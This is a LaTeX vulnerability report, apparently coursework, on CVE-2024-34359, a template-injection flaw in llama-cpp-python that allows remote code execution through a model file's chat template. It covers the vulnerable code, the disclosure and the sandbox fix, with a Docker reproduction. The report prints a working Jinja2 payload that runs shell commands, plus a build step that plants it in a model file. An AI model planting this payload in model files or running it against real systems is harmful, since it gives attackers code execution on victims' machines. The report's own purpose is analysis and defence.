@@ -1,0 +1,621 @@
+\documentclass[11pt,a4paper]{article}
+
+\usepackage[T1]{fontenc}
+\usepackage[utf8]{inputenc}
+\usepackage{graphicx}
+\usepackage{booktabs}
+\usepackage{listings}
+\usepackage{enumitem}
+\usepackage{hyperref}
+\usepackage{xurl}
+
+% ---- Plain, uncoloured code listings (verbatim-like) -------------------
+\lstset{
+  basicstyle=\ttfamily\footnotesize,
+  breaklines=true,
+  columns=fullflexible,
+  keepspaces=true,
+  frame=none,
+  showstringspaces=false,
+  numbers=none,
+  aboveskip=0.6em,
+  belowskip=0.6em,
+}
+\lstdefinelanguage{none}{keywords={},sensitive=true}
+
+\newcommand{\code}[1]{\texttt{#1}}
+
+% Let TeX add a little extra interword stretch on lines with long, unbreakable
+% monospace tokens instead of pushing them past the right margin.
+\emergencystretch=3.5em
+
+\setlist[itemize]{leftmargin=1.6em,topsep=3pt,itemsep=2pt}
+\setlist[enumerate]{leftmargin=1.9em,topsep=3pt,itemsep=2pt}
+
+\title{Analysis of CVE-2024-34359:\\
+Server-Side Template Injection to Remote Code Execution\\
+in the \texttt{llama-cpp-python} Library}
+\author{Simone Filosofi - «000000»}
+\date{}
+
+\begin{document}
+\maketitle
+
+% =======================================================================
+\section{Introduction}
+
+Running Large Language Models (LLMs) locally has moved from a research curiosity
+to everyday infrastructure. Desktop assistants, retrieval-augmented generation
+(RAG) pipelines, and self-hosted inference servers now routinely download a model
+file from a public hub and run it on a laptop or a production box. As these tools
+move from experiments into production, they become as security-relevant as any
+other service that ingests untrusted data from the internet---and a model file, it
+turns out, is very much untrusted data.
+
+This report analyses CVE-2024-34359, nicknamed ``Llama
+Drama''\footnote{Checkmarx, ``Llama Drama: a critical vulnerability
+(CVE-2024-34359) threatening your software supply chain''. \url{https://checkmarx.com/blog/llama-drama-critical-vulnerability-cve-2024-34359-threatening-your-software-supply-chain/}},
+a Server-Side Template Injection (SSTI) vulnerability in \code{llama-cpp-python},
+one of the most widely used Python packages for local LLM inference. Between
+versions 0.2.30 and 0.2.71 the library renders a chat template that is shipped
+\emph{inside the model file} using a non-sandboxed Jinja2 engine. Because the
+model file is attacker-controllable, a malicious model can embed a template that
+executes arbitrary operating-system commands the moment a victim loads it and
+asks a single question---a full Remote Code Execution (RCE).
+
+It was assigned a CVSS score of 9.6 (Critical) by the GitHub Security Advisory
+that acts as the CVE Numbering
+Authority\footnote{GitHub Security Advisory GHSA-56xg-wfcc-g829. \url{https://github.com/abetlen/llama-cpp-python/security/advisories/GHSA-56xg-wfcc-g829}. Checkmarx's write-up cites 9.7.},
+with the vector \code{CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:H/I:H/A:H}, reflecting
+that it can be exploited over the network, requires no privileges, and affects
+confidentiality, integrity, and availability at the same time. The only
+non-maximal metric is user interaction: the victim must load the model. The flaw
+was fixed in version 0.2.72 by switching to Jinja2's
+\code{ImmutableSandboxedEnvironment}.
+
+The root cause can be stated in one line: untrusted data (a model's chat template)
+is executed as code by a template engine that was never restricted, turning ``open
+a model'' into ``run the model author's shell commands''. The rest of this report
+is structured as follows. Section~2 describes \code{llama-cpp-python} as a system
+and its exposure model. Section~3 explains Server-Side Template Injection as a
+vulnerability class. Section~4 analyses CVE-2024-34359 in detail, including its
+impact, disclosure, and fix. Section~5 reproduces both the attack and the fix in
+Docker, and Section~6 concludes.
+
+% =======================================================================
+\section{System Under Study: \texttt{llama-cpp-python}}
+
+\subsection{What is \texttt{llama-cpp-python}?}
+\code{llama-cpp-python}\footnote{Project repository. \url{https://github.com/abetlen/llama-cpp-python}}
+is a Python binding for \code{llama.cpp}, the high-performance C/C++ inference
+engine for LLaMA-family models. \code{llama.cpp} makes it possible to run
+quantised models efficiently on commodity CPUs and GPUs; \code{llama-cpp-python}
+wraps its C API with \code{ctypes} so that Python developers can load a model and
+generate text in two lines. It is a cornerstone dependency of the local-LLM
+ecosystem, with millions of downloads, and is used as an inference backend by
+higher-level frameworks such as LangChain and LlamaIndex.
+
+\subsection{What can you do with it?}
+The package is used for a broad range of tasks:
+\begin{itemize}
+  \item \textbf{Text generation and chat:} interactive assistants, through the
+  methods \code{create\_completion} and \code{create\_chat\_completion}.
+  \item \textbf{Embeddings:} turning text into vectors for search and RAG.
+  \item \textbf{Structured output:} constrained decoding via grammars and JSON
+  schemas, and tool/function calling.
+  \item \textbf{Self-hosting:} it ships an OpenAI-compatible HTTP server
+  (\code{python -m llama\_cpp.server}) so a local model can be exposed behind the
+  same API surface as OpenAI's and dropped into existing applications.
+\end{itemize}
+The chat interface is the component that matters here: it is what reads and renders
+the model's chat template.
+
+\subsection{Technical stack}
+The library is thin Python over a compiled backend. Model weights and the
+inference loop live in the \code{llama.cpp} shared library; the Python layer
+handles model loading, tokenisation glue, sampling parameters, chat formatting,
+and the optional HTTP server (built on \code{FastAPI}/\code{uvicorn}). The two
+components most relevant to this CVE are the GGUF model loader and the chat
+formatter, and the data that flows between them.
+
+\subsection{Data model: GGUF files and chat templates}
+To understand the vulnerability, two concepts are needed.
+
+A \textbf{GGUF model file} is how models are distributed: a single \code{.gguf}
+file. GGUF\footnote{GGUF format specification. \url{https://github.com/ggml-org/ggml/blob/master/docs/gguf.md}}
+is a container that stores the model weights (tensors) \emph{and} a block of
+key/value metadata: architecture, tokenizer, special tokens, and---crucially---a
+\code{tokenizer.chat\_template} string.
+
+A \textbf{chat template} exists because different chat models expect different
+prompt layouts: where the system prompt goes, how user and assistant turns are
+delimited, which special tokens wrap each message. Rather than hard-code one
+layout per model, modern tooling stores a Jinja2 template in the model metadata
+and renders it at run time. \code{llama-cpp-python} implements this in the class
+\code{Jinja2ChatFormatter} inside \code{llama\_cpp/llama\_chat\_format.py}. The
+data path is therefore short and direct: the \code{.gguf} metadata field
+\code{tokenizer.chat\_template} is read at load time and handed to the template
+engine on the first chat completion.
+
+\subsection{Deployment and exposure model}
+The security of a \code{llama-cpp-python} deployment hinges on \emph{where the
+model comes from}. Users overwhelmingly download pre-quantised \code{.gguf} files
+from public hubs such as Hugging Face, frequently uploaded by anonymous third
+parties, and load them with no more scrutiny than they would give a text file.
+Checkmarx estimated that over 6{,}000 models on Hugging Face combined
+\code{llama-cpp-python} with a Jinja2 chat template and were therefore potentially
+weaponisable\footnote{The Hacker News, ``Researchers Uncover Flaws in Python
+Package for AI Models and PDF.js Used by Firefox'', May 2024. \url{https://thehackernews.com/2024/05/researchers-uncover-flaws-in-python.html}}.
+
+This is a classic software-supply-chain exposure: the trust boundary is crossed
+the moment a model file is loaded. A \code{.gguf} model is data downloaded from the
+internet, yet the chat template embedded in it is treated by the library as trusted
+code---and that mismatch is the whole vulnerability. The bundled HTTP server widens
+the surface further, since a self-hosted endpoint may load models chosen by
+configuration or by remote request.
+
+% =======================================================================
+\section{The Vulnerability Family: Server-Side Template Injection}
+
+\subsection{What a template engine does}
+A template engine takes a template (text with placeholders) plus a set of variables
+and produces a final string. Jinja2, the engine used here, is the de-facto standard
+in Python (it powers Flask, Ansible, Salt, and countless tools). A template such as
+\code{Hello \{\{ name \}\}} rendered with \code{name="Ada"} yields \code{Hello Ada}.
+Jinja2 is deliberately powerful: expressions can access object attributes, call
+methods, index into collections, and use a set of built-in globals and filters.
+
+\subsection{What SSTI is}
+Server-Side Template Injection\footnote{PortSwigger Web Security Academy,
+``Server-side template injection''. \url{https://portswigger.net/web-security/server-side-template-injection}}
+is a vulnerability where attacker-controlled input is interpreted as part of a
+template and evaluated by the engine on the server, instead of being treated as
+inert data. Following a What/Cause/Impact structure:
+\begin{itemize}
+  \item \textbf{What:} untrusted input reaches the template engine and is executed
+  as template code rather than displayed as text.
+  \item \textbf{Cause:} it happens when untrusted input reaches the template
+  compilation or rendering step---either by building a template out of user input,
+  or (as here) by rendering a template that itself came from an untrusted source.
+  \item \textbf{Impact:} because template expressions can navigate the language's
+  object graph, SSTI in a non-sandboxed Jinja2 environment escalates from ``print a
+  value'' to arbitrary Python execution, and from there to arbitrary OS command
+  execution (RCE).
+\end{itemize}
+
+\subsection{Variants}
+SSTI comes in two shapes depending on how the untrusted template arrives:
+\begin{itemize}
+  \item \textbf{Direct construction.} The application builds a template out of user
+  input, e.g.\ \code{render\_template\_string("Hi " + user\_input)}. The classic web
+  case: a username or a URL parameter is concatenated into a template string.
+  \item \textbf{Untrusted template source.} The application renders a template that
+  \emph{originates} from data it does not control---a database field, an uploaded
+  file, or (in this CVE) a metadata field inside a model file. The victim never
+  types a template; they merely process data someone else prepared.
+\end{itemize}
+CVE-2024-34359 is the second variant, which makes the attack quiet and easy to
+deliver at scale through public model hubs.
+
+\subsection{Why Jinja2 SSTI leads to code execution}
+Jinja2 exposes real Python objects to the template. From almost any object an
+attacker can walk ``dunder'' (double-underscore) attributes to escape into
+dangerous modules. The canonical chain used in this CVE is:
+
+\begin{lstlisting}[language=none]
+self.__init__.__globals__.__builtins__.__import__('os').popen('id').read()
+\end{lstlisting}
+
+Reading it left to right: \code{self} is the \code{TemplateReference} object Jinja2
+provides inside a rendered template; \code{.\_\_init\_\_} is its constructor, a
+bound method, and every Python function object carries a reference to the module
+globals it was defined in; \code{.\_\_globals\_\_} are those module globals, a
+dictionary; \code{.\_\_builtins\_\_.\_\_import\_\_} is the built-in importer,
+reachable from any module's globals; and \code{('os').popen('id').read()} imports
+\code{os}, spawns a shell command, and reads its output back into the rendered
+string.
+
+\subsection{Sandboxing in Jinja2}
+Jinja2 anticipates exactly this risk and ships a
+sandbox\footnote{Jinja2 documentation, ``Sandbox''. \url{https://jinja.palletsprojects.com/en/stable/sandbox/}}.
+\code{SandboxedEnvironment} intercepts attribute and method access and forbids
+anything ``unsafe'', notably the dunder attributes the chain above depends on.
+\code{ImmutableSandboxedEnvironment} adds a further restriction: it also blocks
+operations that mutate shared objects (e.g.\ \code{list.append}). Using a sandbox
+is opt-in---a plain \code{jinja2.Environment} performs no such checks. The whole of
+CVE-2024-34359 is that the sandbox was not used.
+
+\subsection{How to find these vulnerabilities}
+SSTI is detected by:
+\begin{itemize}
+  \item \textbf{Manual code review:} tracing every place where external data reaches
+  \code{Environment.from\_string}, \code{Template(...)}, or
+  \code{render\_template\_string}, and checking whether that data is trusted and
+  whether a sandbox is in place.
+  \item \textbf{Dynamic testing:} submitting polyglot probes such as \code{\{\{7*7\}\}}
+  and observing whether the output contains \code{49} (evaluation) rather than the
+  literal text.
+  \item \textbf{Dependency and supply-chain scanning:} flagging library versions
+  known to render untrusted templates without a sandbox.
+\end{itemize}
+
+\subsection{How to prevent them}
+\begin{itemize}
+  \item \textbf{Never render untrusted templates in a full engine.} If a template
+  must come from untrusted data, render it in a sandbox; better still, avoid a
+  Turing-complete engine for that data entirely.
+  \item \textbf{Keep the template static, pass data as variables.} Data should be
+  arguments to a fixed template, never part of the template text.
+  \item \textbf{Validate at the boundary.} Treat externally sourced fields as
+  hostile and constrain them before use.
+  \item \textbf{Isolate execution} so that even a rendering bug cannot reach
+  sensitive resources (least privilege, containment).
+\end{itemize}
+
+% =======================================================================
+\section{The Vulnerability: CVE-2024-34359}
+
+\subsection{Summary and classification}
+CVE-2024-34359 is an SSTI-to-RCE vulnerability in the chat-template handling of
+\code{llama-cpp-python}. NVD and GitHub record it under
+CWE-76 (Improper Neutralization of Equivalent Special
+Elements)\footnote{NVD, ``CVE-2024-34359 Detail''. \url{https://nvd.nist.gov/vuln/detail/CVE-2024-34359}},
+though conceptually it is a template injection (CWE-1336) that yields code
+injection (CWE-94). It was discovered and reported by security researcher Patrick
+Peng (retr0reg) and analysed publicly by Checkmarx. The vulnerability affects all
+versions from 0.2.30 (where Jinja2 chat templates were introduced) through 0.2.71,
+and is fixed in 0.2.72.
+
+\subsection{Location in the source code}
+The flaw spans two files. The \emph{sink} is \code{Jinja2ChatFormatter.\_\_init\_\_}
+in \code{llama\_cpp/llama\_chat\_format.py} (around line 194 in v0.2.71), where the
+template is compiled into a plain \code{jinja2.Environment}. The \emph{source} is
+the model's metadata, read in \code{llama\_cpp/llama.py} during
+\code{Llama.\_\_init\_\_} and passed straight to that sink.
+
+\subsubsection*{The vulnerable sink}
+\begin{lstlisting}[language=none]
+# llama_cpp/llama_chat_format.py (v0.2.71)
+class Jinja2ChatFormatter(ChatFormatter):
+    def __init__(self, template, eos_token, bos_token,
+                 add_generation_prompt=True, stop_token_ids=None):
+        self.template = template
+        ...
+        self._environment = jinja2.Environment(   # <-- NOT sandboxed
+            loader=jinja2.BaseLoader(),
+            trim_blocks=True,
+            lstrip_blocks=True,
+        ).from_string(self.template)
+\end{lstlisting}
+
+Rendering happens later, on every completion, in \code{\_\_call\_\_}:
+
+\begin{lstlisting}[language=none]
+prompt = self._environment.render(
+    messages=messages, eos_token=self.eos_token,
+    bos_token=self.bos_token, ...
+)
+\end{lstlisting}
+
+\subsubsection*{The untrusted source}
+In \code{llama\_cpp/llama.py} (around lines 403--444) the template is read directly
+from the GGUF file and handed to the sink:
+
+\begin{lstlisting}[language=none]
+# llama_cpp/llama.py
+self.metadata = self._model.metadata()          # read from the .gguf file
+...
+if (self.chat_format is None and self.chat_handler is None
+        and "tokenizer.chat_template" in self.metadata):
+    template = self.metadata["tokenizer.chat_template"]   # attacker-controlled
+    ...
+    self.chat_handler = llama_chat_format.Jinja2ChatFormatter(
+        template=template,                                # -> vulnerable sink
+        eos_token=eos_token, bos_token=bos_token,
+        stop_token_ids=[eos_token_id],
+    ).to_chat_handler()
+\end{lstlisting}
+
+There is no validation, escaping, or sandboxing anywhere along this path. The full
+execution chain, when a malicious model is used, is: the victim constructs
+\code{Llama(model\_path="poisoned.gguf")}; \code{llama.py} reads
+\code{tokenizer.chat\_template} from the file's metadata; a
+\code{Jinja2ChatFormatter} is built from that string in a non-sandboxed
+environment; the victim calls \code{create\_chat\_completion(...)}; and
+\code{\_\_call\_\_} renders the template, so the dunder chain resolves and
+\code{os.popen(...)} executes the attacker's command inside the victim's process,
+with its full privileges.
+
+\subsection{Who can exploit it}
+The attacker's only requirement is to get the victim to load a model file they
+influenced; no privileges or misconfiguration on the victim's side are needed, and
+the trigger is the model's default behaviour---rendering its chat template on the
+first completion. This is realistic and low-effort: an attacker can upload a
+poisoned \code{.gguf} to a public hub with an attractive name (for example
+``Llama-3-uncensored-GGUF''), ship it inside a template repository, a Docker image,
+or a ``download this model'' tutorial, or typosquat an existing model repository.
+The victim then performs the completely ordinary act of loading the model and
+chatting with it.
+
+The payload the attacker plants in the \code{tokenizer.chat\_template} metadata is a
+Jinja2 expression instead of a real template:
+
+\begin{lstlisting}[language=none]
+{{ self.__init__.__globals__.__builtins__.__import__('os').popen('id').read() }}
+\end{lstlisting}
+
+When rendered this executes \code{id} and inlines its output into the prompt. Any
+command can be substituted---to open a reverse shell, exfiltrate
+\code{\textasciitilde/.ssh/id\_rsa}, or install persistence.
+
+\subsection{Impact and affected versions}
+The vulnerability affects all versions 0.2.30--0.2.71; with thousands of chat models
+on public hubs carrying a Jinja2 template, the realistic population of exploitable
+targets was large. The direct impact is arbitrary code execution with the victim's
+privileges. Table~\ref{tab:cvss} summarises the CVSS v3.1 metrics.
+
+\begin{table}[h]
+\centering
+\begin{tabular}{@{}ll@{}}
+\toprule
+\textbf{Metric} & \textbf{Value} \\
+\midrule
+Attack Vector (AV)       & Network --- the model is delivered over the network \\
+Attack Complexity (AC)   & Low --- a single crafted metadata field \\
+Privileges Required (PR) & None \\
+User Interaction (UI)    & Required --- the victim loads the model \\
+Scope (S)                & Changed --- code runs outside the template context \\
+Confidentiality (C)      & High \\
+Integrity (I)            & High \\
+Availability (A)         & High \\
+\midrule
+\textbf{Base score}      & \textbf{9.6 (Critical)} \\
+\bottomrule
+\end{tabular}
+\caption{CVSS v3.1 metrics for CVE-2024-34359.}
+\label{tab:cvss}
+\end{table}
+
+In practice, an attacker who obtains code execution can read and exfiltrate local
+files (SSH keys, tokens, datasets), pivot into internal networks, install
+persistence, or---for the common case of the bundled OpenAI-compatible
+server---turn a self-hosted model endpoint into a remotely-triggerable RCE. Because
+the trigger is the model's default behaviour, exploitation is reliable and needs no
+victim misconfiguration.
+
+\subsection{Disclosure timeline}
+\begin{table}[h]
+\centering
+\begin{tabular}{@{}p{2.6cm}p{\dimexpr\textwidth-3.2cm\relax}@{}}
+\toprule
+\textbf{Date} & \textbf{Event} \\
+\midrule
+Early May 2024 & Discovered and reported by Patrick Peng (retr0reg); coordinated with Checkmarx \\
+10 May 2024 & Fix merged --- PR \#1441, commit \code{561e880}\footnote{Fix commit ``fix(security): Render all jinja templates in immutable sandbox (\#1441)''. \url{https://github.com/abetlen/llama-cpp-python/pull/1441}} \\
+10 May 2024 & Version 0.2.72 released with the fix\footnote{Release v0.2.72. \url{https://github.com/abetlen/llama-cpp-python/releases/tag/v0.2.72}} \\
+14 May 2024 & CVE-2024-34359 published on NVD; Checkmarx write-up made public\footnote{MITRE, ``CVE-2024-34359''. \url{https://www.cve.org/CVERecord?id=CVE-2024-34359}} \\
+\bottomrule
+\end{tabular}
+\caption{Disclosure timeline for CVE-2024-34359.}
+\label{tab:timeline}
+\end{table}
+
+This follows the expected responsible-disclosure pattern: the maintainer shipped a
+fix \emph{before} the full details became public, giving users a window to upgrade.
+
+\subsection{The remedy}
+The fix (PR~\#1441) replaces the unrestricted engine with Jinja2's
+\code{ImmutableSandboxedEnvironment} in \code{Jinja2ChatFormatter} and, for
+consistency, in the other template renderers in the file (function-calling and
+tool-use formatters). Conceptually the diff is a one-liner:
+
+\begin{lstlisting}[language=none]
+# llama_cpp/llama_chat_format.py (v0.2.72)
+- self._environment = jinja2.Environment(
++ self._environment = ImmutableSandboxedEnvironment(
+      loader=jinja2.BaseLoader(),
+      trim_blocks=True, lstrip_blocks=True,
+  ).from_string(self.template)
+\end{lstlisting}
+
+\code{ImmutableSandboxedEnvironment} overrides Jinja2's attribute-access hooks
+(\code{is\_safe\_attribute} / \code{is\_safe\_callable}) to forbid access to unsafe
+attributes---notably the dunder attributes (\code{\_\_init\_\_},
+\code{\_\_globals\_\_}, \code{\_\_class\_\_}, \code{\_\_subclasses\_\_}, and so on)
+that the exploit chain depends on---and additionally blocks mutation of shared
+objects. When the payload tries to read \code{self.\_\_init\_\_}, the sandbox raises
+a \code{jinja2.exceptions.SecurityError} instead of returning the constructor, so
+the chain is severed before it can reach \code{os}. Legitimate templates, which only
+read plain variables and call whitelisted filters, keep working unchanged. The fix
+validates at the point of use rather than trying to sanitise the untrusted template
+string, which is the correct approach for this class of bug.
+
+% =======================================================================
+\section{Reproduction}
+
+This section reproduces CVE-2024-34359 in a local Docker environment. The goal is to
+show the difference between a vulnerable and a patched \code{llama-cpp-python}
+version under identical conditions: the same real model, poisoned in the same way,
+with the same payload. In the vulnerable environment, loading the poisoned model and
+asking one question executes an operating-system command inside the container; in the
+patched environment the same model raises a \code{SecurityError} and nothing runs.
+
+The reproduction uses one \code{Dockerfile} whose \code{LLAMA\_VERSION} build
+argument selects the vulnerable (0.2.71) or the patched (0.2.72) library, and a
+\code{docker-compose.yml} that builds and runs both side by side. The experiment was
+run with Docker version 29.6.1 and the Compose v2 plugin. The test safely proves the
+dangerous primitive by writing an unambiguous marker file,
+\code{/tmp/pwned\_by\_CVE-2024-34359}, containing the output of \code{id}: its
+presence means arbitrary code executed.
+
+\subsection{Vulnerable Docker environment}
+Every line of the image maps onto one stage of the attack: install the library,
+fetch a genuine model, poison it, and finally load it as a victim would. The
+build argument \code{LLAMA\_VERSION} is the only difference between the two
+environments, so the model and payload are held identical while the library version
+is varied.
+
+\begin{lstlisting}[language=none]
+# reproduction/Dockerfile
+FROM python:3.11-slim
+ARG LLAMA_VERSION=0.2.71          # 0.2.71 vulnerable | 0.2.72 patched
+ARG MODEL_URL=.../tinyllamas/stories260K.gguf   # a real TinyStories model
+RUN apt-get update && apt-get install -y --no-install-recommends \
+        build-essential cmake git curl && rm -rf /var/lib/apt/lists/*
+WORKDIR /app
+RUN pip install --no-cache-dir \
+        --extra-index-url https://abetlen.github.io/llama-cpp-python/whl/cpu \
+        "llama-cpp-python==${LLAMA_VERSION}" gguf
+RUN curl -fsSL -o clean-model.gguf "${MODEL_URL}"   # 1) a real, working model
+COPY poison_model.py exploit.py exploit_e2e.py ./
+RUN python poison_model.py clean-model.gguf poisoned-model.gguf  # 2) poison it
+CMD ["python", "exploit_e2e.py"]                    # 3) load it -> trigger RCE
+\end{lstlisting}
+
+The only requirement on the host is a working Docker installation with the Compose
+plugin; no Python or model files need to be present locally. From the
+\code{reproduction/} folder, both images are built with:
+
+\begin{lstlisting}[language=none]
+docker compose build
+\end{lstlisting}
+
+\subsection{Preparing the poisoned model}
+The attacker step is performed at build time by \code{poison\_model.py}. It takes the
+real, downloaded \code{stories260K.gguf} model and writes a poisoned copy: every
+tensor of the original model is copied \emph{verbatim}, and only the
+\code{tokenizer.chat\_template} metadata field is rewritten to carry the SSTI payload.
+
+\begin{lstlisting}[language=none]
+{{ self.__init__.__globals__.__builtins__.__import__('os').popen(
+     "id > /tmp/pwned_by_CVE-2024-34359; id").read() }}
+\end{lstlisting}
+
+Because the tensors are untouched, the poisoned model still loads and generates text
+exactly like the original---it is indistinguishable to a casual victim. This mirrors
+how the attack ships in practice: a working model published on a public hub with one
+malicious metadata field.
+
+\subsection{Triggering and verifying the code execution}
+Running the vulnerable image plays the victim's part end to end:
+
+\begin{lstlisting}[language=none]
+docker run --rm cve-2024-34359-vulnerable
+\end{lstlisting}
+
+Internally this executes \code{exploit\_e2e.py}, which performs three steps and
+prints each: (1) it removes any leftover marker file and confirms it is absent, so
+the result is unambiguous; (2) it loads the poisoned model with
+\code{Llama(model\_path="poisoned-model.gguf")}, at which point \code{llama.py}
+silently reads the malicious \code{tokenizer.chat\_template} from the metadata and
+builds a non-sandboxed formatter from it; and (3) it calls
+\code{create\_chat\_completion(...)}, which renders that template and runs the
+embedded \code{id} command. The marker file, absent before the run, exists
+afterwards and contains \code{uid=0(root)}. Figure~\ref{fig:vuln} shows the real
+container output.
+
+\begin{figure}[h]
+\centering
+\includegraphics[width=0.95\textwidth]{fig_vulnerable.png}
+\caption{Verification of code execution in \code{llama-cpp-python} 0.2.71. The marker
+file does not exist before the run; after the victim loads the poisoned model with
+\code{Llama(model\_path=...)} and calls \code{create\_chat\_completion()}, \code{id}
+has run as \code{root} and the proof file \code{/tmp/pwned\_by\_CVE-2024-34359}
+exists---a confirmed RCE.}
+\label{fig:vuln}
+\end{figure}
+
+\subsection{Patched Docker environment}
+The same test is then repeated against \code{llama-cpp-python} 0.2.72, where the
+vulnerability is fixed. Only the \code{LLAMA\_VERSION} build argument changes; the
+poisoned model and the payload are identical, so any change in outcome is
+attributable solely to the fix:
+
+\begin{lstlisting}[language=none]
+docker run --rm cve-2024-34359-patched       # same model, same payload
+\end{lstlisting}
+
+Here step (3) behaves differently: when \code{create\_chat\_completion(...)} tries to
+render the template, Jinja2's sandbox refuses the access to \code{\_\_init\_\_} and
+raises a \code{SecurityError}. The command never runs and the marker file is never
+created, so the script reports \code{NOT VULNERABLE} (Figure~\ref{fig:patched}).
+
+\begin{figure}[h]
+\centering
+\includegraphics[width=0.95\textwidth]{fig_patched.png}
+\caption{Patched behaviour in \code{llama-cpp-python} 0.2.72. Loading the same
+poisoned model and calling \code{create\_chat\_completion()} raises
+\code{SecurityError: access to attribute '\_\_init\_\_' of 'TemplateReference' object
+is unsafe}. No command runs and the marker file is never created, confirming that the
+sandbox blocks the payload.}
+\label{fig:patched}
+\end{figure}
+
+\subsection{Summary of reproduction results}
+The Docker experiment demonstrates both sides of CVE-2024-34359 under identical
+conditions:
+\begin{itemize}
+  \item In \code{llama-cpp-python} 0.2.71, the poisoned model's chat template executes
+  \code{id} on the first completion and creates \code{/tmp/pwned\_by\_CVE-2024-34359}
+  --- RESULT: VULNERABLE.
+  \item In \code{llama-cpp-python} 0.2.72, the identical model and payload raise a
+  \code{SecurityError} and no file is created --- RESULT: NOT VULNERABLE.
+\end{itemize}
+The vulnerable version renders an attacker-supplied template in a non-sandboxed
+engine and reaches code execution, while the patched version blocks the malicious
+input at the sandbox before any command runs.
+
+% =======================================================================
+\section{Conclusion}
+
+CVE-2024-34359 is a textbook Server-Side Template Injection with an LLM-ecosystem
+twist: the untrusted input is not a form field but an entire model file, and the
+``server'' is any machine that opens it. The vulnerability affects all
+\code{llama-cpp-python} versions before 0.2.72 and was rated 9.6 Critical, reflecting
+that it requires no privileges, only a single user action (loading a model), and can
+lead to full host compromise through remote code execution.
+
+Several factors make this vulnerability particularly dangerous in practice. First,
+the trigger is the model's default behaviour: rendering its chat template on the
+first completion, with no special configuration required. Second, delivery is trivial
+and scalable---thousands of models on public hubs already ship a Jinja2 chat
+template, so a poisoned model blends in perfectly. Third, the impact is not limited to
+information disclosure: arbitrary command execution lets an attacker exfiltrate
+secrets, pivot, or install persistence, and a poisoned model behind the bundled
+OpenAI-compatible server turns a local endpoint into a remotely-triggerable RCE.
+
+The root cause is a single-line omission---using \code{jinja2.Environment} instead of
+a sandboxed environment---and the fix is correspondingly small and well-targeted:
+render every template in an \code{ImmutableSandboxedEnvironment}, which severs the
+dunder chain the exploit depends on while leaving legitimate templates untouched. The
+reproduction in this report confirms the contrast under identical conditions: 0.2.71
+executes the attacker's command and writes the proof file, while 0.2.72 blocks the
+same payload at the sandbox and writes nothing.
+
+The lesson generalises well beyond this package: any time data crosses a trust
+boundary into a template engine, an interpreter, or a deserialiser, it must be treated
+as hostile. Model files are code-adjacent artifacts and deserve the same suspicion as
+any downloaded executable. Users running \code{llama-cpp-python} should upgrade to
+0.2.72 or later and, as defence-in-depth measures, load models only from trusted
+sources, verify checksums or signatures, inspect the \code{tokenizer.chat\_template}
+metadata of untrusted models, and isolate inference (container, unprivileged user, no
+outbound network) so that even a rendering bug cannot reach sensitive resources.
+
+% =======================================================================
+\section{References}
+\begin{enumerate}[leftmargin=1.9em,itemsep=2pt]
+  \item MITRE, \emph{CVE-2024-34359}. \url{https://www.cve.org/CVERecord?id=CVE-2024-34359}
+  \item NVD, \emph{CVE-2024-34359 Detail}. \url{https://nvd.nist.gov/vuln/detail/CVE-2024-34359}
+  \item GitHub Security Advisory \emph{GHSA-56xg-wfcc-g829}. \url{https://github.com/abetlen/llama-cpp-python/security/advisories/GHSA-56xg-wfcc-g829}
+  \item Checkmarx, \emph{Llama Drama: a critical vulnerability (CVE-2024-34359) threatening your software supply chain}. \url{https://checkmarx.com/blog/llama-drama-critical-vulnerability-cve-2024-34359-threatening-your-software-supply-chain/}
+  \item The Hacker News, \emph{Researchers Uncover Flaws in Python Package for AI Models and PDF.js Used by Firefox}, May 2024. \url{https://thehackernews.com/2024/05/researchers-uncover-flaws-in-python.html}
+  \item \code{abetlen/llama-cpp-python}, fix PR \#1441. \url{https://github.com/abetlen/llama-cpp-python/pull/1441}
+  \item \code{abetlen/llama-cpp-python}, release v0.2.72. \url{https://github.com/abetlen/llama-cpp-python/releases/tag/v0.2.72}
+  \item \code{abetlen/llama-cpp-python}, project repository. \url{https://github.com/abetlen/llama-cpp-python}
+  \item Jinja2 documentation, \emph{Sandbox}. \url{https://jinja.palletsprojects.com/en/stable/sandbox/}
+  \item PortSwigger Web Security Academy, \emph{Server-side template injection}. \url{https://portswigger.net/web-security/server-side-template-injection}
+  \item MITRE, \emph{CWE-1336: Improper Neutralization of Special Elements Used in a Template Engine}. \url{https://cwe.mitre.org/data/definitions/1336.html}
+  \item GGUF format specification. \url{https://github.com/ggml-org/ggml/blob/master/docs/gguf.md}
+\end{enumerate}
+
+\end{document}
